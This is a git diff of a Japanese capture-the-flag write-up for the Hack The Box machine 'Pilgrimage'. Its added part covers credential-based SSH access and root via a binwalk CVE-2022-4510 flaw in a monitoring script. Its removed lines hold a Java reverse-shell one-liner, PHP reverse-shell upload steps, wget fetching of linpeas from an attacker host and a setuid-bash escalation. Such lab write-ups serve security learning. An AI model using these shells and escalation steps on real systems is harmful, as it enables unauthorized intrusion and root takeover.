@@ -1,6 +1,10 @@
 # Machine - Pilgrimage
 
-　　
+Linux
+
+サービスで使っているコマンド(imagemagic, binwalk)の脆弱性を付く問題。
+サービス構築にコマンドを使っていると、そこを突くこともできるという学び。
+
 ## port scan
 
 git リポジトリがあるみたい。
@@ -231,88 +235,94 @@ login.phpをみると、
 ```
 
 emily/abigchonkyboi123 という組み合わせであることがわかった。
-
 ## Foothold
-### Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat She␀␀␀et](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
 
+### SSHでアクセス
 
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-```
-
-
-### phpのリバースシェル
-#PHP の #Reverseshell は
-```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
-
-上記ファイルのIP/portを自身のIPと適当なポートにして
-アップロードする。
-
-Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
-
-### 使いやすいシェル
+emily/abigchonkyboi123　でログインできた。
 
 ```
-python3 -c'import pty;pty.spawn("/bin/bash")'
-```
+┌──(kali㉿kali)-[~]
+└─$ ssh pilgrimage.htb -l emily                                                                                                                                                     255 ⨯
+emily@pilgrimage.htb's password: 
+Linux pilgrimage 5.10.0-23-amd64 #1 SMP Debian 5.10.179-1 (2023-05-12) x86_64
 
+The programs included with the Debian GNU/Linux system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Debian GNU/Linux comes with ABSOLUTELY NO WARRANTY, to the extent
+permitted by applicable law.
+Last login: Sun Aug 13 04:24:28 2023 from 10.10.14.56
+emily@pilgrimage:~$ ls
+binwalk_exploit.png  user.txt
+```
 ## 管理者権限を取得
 
-### LinPEAS
+### 散策
 
-権限昇格のための情報を収集する #LinPEAS [github](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS) を実行する。
+/usr/sbin/malwarescan.sh 変なスクリプト発見
 
-strapiサーバにはDNSがないので、kaliローカルに置いたファイルをwgetしてもっていく。
-
-```
-kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/linpeas.sh
-
-kali $ python3 -m http.server 8000
-
-strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
-strapi@horizontall:/tmp$ chmod +x linpeas.sh
-strapi@horizontall:/tmp$ ./linpeas.sh
-
-```
-
-```
-# Output to file
-./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
-less -r /dev/shm/linpeas.txt #Read with colors
-```
-
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
-
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
-
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
-
-
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
-[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
-
-### bashのセットUIDビット
-
-```
-chmod u+s /usr/bin/bash
-```
-
--pオプションをつけることで、bashの所有者rootとしてログインできる。
 ```victim
-sau@pc:~$ bash -p
-bash-5.0# 
+
+emily@pilgrimage:~$ ps aux
+root         624  0.0  0.0   6816  2924 ?        Ss   04:13   0:00 /bin/bash /usr/sbin/malwarescan.sh
+
+emily@pilgrimage:~$ sudo -l
+[sudo] password for emily: 
+Sorry, user emily may not run sudo on pilgrimage.
+
+emily@pilgrimage:~$ env
+SHELL=/bin/bash
+LANGUAGE=en_AU:en
+PWD=/home/emily
+LOGNAME=emily
+XDG_SESSION_TYPE=tty
+MOTD_SHOWN=pam
+HOME=/home/emily
+LANG=en_AU.UTF-8
+LS_COLORS=rs=0:di=01;34:ln=01;36:mh=00:pi=40;33:so=01;35:do=01;35:bd=40;33;01:cd=40;33;01:or=40;31;01:mi=00:su=37;41:sg=30;43:ca=30;41:tw=30;42:ow=34;42:st=37;44:ex=01;32:*.tar=01;31:*.tgz=01;31:*.arc=01;31:*.arj=01;31:*.taz=01;31:*.lha=01;31:*.lz4=01;31:*.lzh=01;31:*.lzma=01;31:*.tlz=01;31:*.txz=01;31:*.tzo=01;31:*.t7z=01;31:*.zip=01;31:*.z=01;31:*.dz=01;31:*.gz=01;31:*.lrz=01;31:*.lz=01;31:*.lzo=01;31:*.xz=01;31:*.zst=01;31:*.tzst=01;31:*.bz2=01;31:*.bz=01;31:*.tbz=01;31:*.tbz2=01;31:*.tz=01;31:*.deb=01;31:*.rpm=01;31:*.jar=01;31:*.war=01;31:*.ear=01;31:*.sar=01;31:*.rar=01;31:*.alz=01;31:*.ace=01;31:*.zoo=01;31:*.cpio=01;31:*.7z=01;31:*.rz=01;31:*.cab=01;31:*.wim=01;31:*.swm=01;31:*.dwm=01;31:*.esd=01;31:*.jpg=01;35:*.jpeg=01;35:*.mjpg=01;35:*.mjpeg=01;35:*.gif=01;35:*.bmp=01;35:*.pbm=01;35:*.pgm=01;35:*.ppm=01;35:*.tga=01;35:*.xbm=01;35:*.xpm=01;35:*.tif=01;35:*.tiff=01;35:*.png=01;35:*.svg=01;35:*.svgz=01;35:*.mng=01;35:*.pcx=01;35:*.mov=01;35:*.mpg=01;35:*.mpeg=01;35:*.m2v=01;35:*.mkv=01;35:*.webm=01;35:*.webp=01;35:*.ogm=01;35:*.mp4=01;35:*.m4v=01;35:*.mp4v=01;35:*.vob=01;35:*.qt=01;35:*.nuv=01;35:*.wmv=01;35:*.asf=01;35:*.rm=01;35:*.rmvb=01;35:*.flc=01;35:*.avi=01;35:*.fli=01;35:*.flv=01;35:*.gl=01;35:*.dl=01;35:*.xcf=01;35:*.xwd=01;35:*.yuv=01;35:*.cgm=01;35:*.emf=01;35:*.ogv=01;35:*.ogx=01;35:*.aac=00;36:*.au=00;36:*.flac=00;36:*.m4a=00;36:*.mid=00;36:*.midi=00;36:*.mka=00;36:*.mp3=00;36:*.mpc=00;36:*.ogg=00;36:*.ra=00;36:*.wav=00;36:*.oga=00;36:*.opus=00;36:*.spx=00;36:*.xspf=00;36:
+SSH_CONNECTION=10.10.14.8 47774 10.10.11.219 22
+XDG_SESSION_CLASS=user
+TERM=tmux-256color
+USER=emily
+SHLVL=1
+XDG_SESSION_ID=28
+XDG_RUNTIME_DIR=/run/user/1000
+SSH_CLIENT=10.10.14.8 47774 22
+PATH=/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games
+SSH_TTY=/dev/pts/0
+_=/usr/bin/env
 ```
+
+/var/www/pilgrimage.htb/shrunk/にアップロードしたファイルをbinwalkでチェックするスクリプトみたいだ。
+
+```sh
+emily@pilgrimage:~$ cat /usr/sbin/malwarescan.sh
+#!/bin/bash
+
+blacklist=("Executable script" "Microsoft executable")
+
+/usr/bin/inotifywait -m -e create /var/www/pilgrimage.htb/shrunk/ | while read FILE; do
+        filename="/var/www/pilgrimage.htb/shrunk/$(/usr/bin/echo "$FILE" | /usr/bin/tail -n 1 | /usr/bin/sed -n -e 's/^.*CREATE //p')"
+        binout="$(/usr/local/bin/binwalk -e "$filename")"
+        for banned in "${blacklist[@]}"; do
+                if [[ "$binout" == *"$banned"* ]]; then
+                        /usr/bin/rm "$filename"
+                        break
+                fi
+        done
+done
+
+emily@pilgrimage:~$ binwalk
+Binwalk v2.3.2           
+Craig Heffner, ReFirmLabs
+https://github.com/ReFirmLabs/binwalk    
+```
+
+Binwalk v2.3.2には、CVE-2022-4510でRCEできるとのこと。
+
+https://www.exploit-db.com/exploits/51249
+
+上記スクリプトで画像にリバースシェルのコードを含ませて、
+/var/www/pilgrimage.htb/shrunk/　にファイルを置くことで、root権限のシェルが取れた。
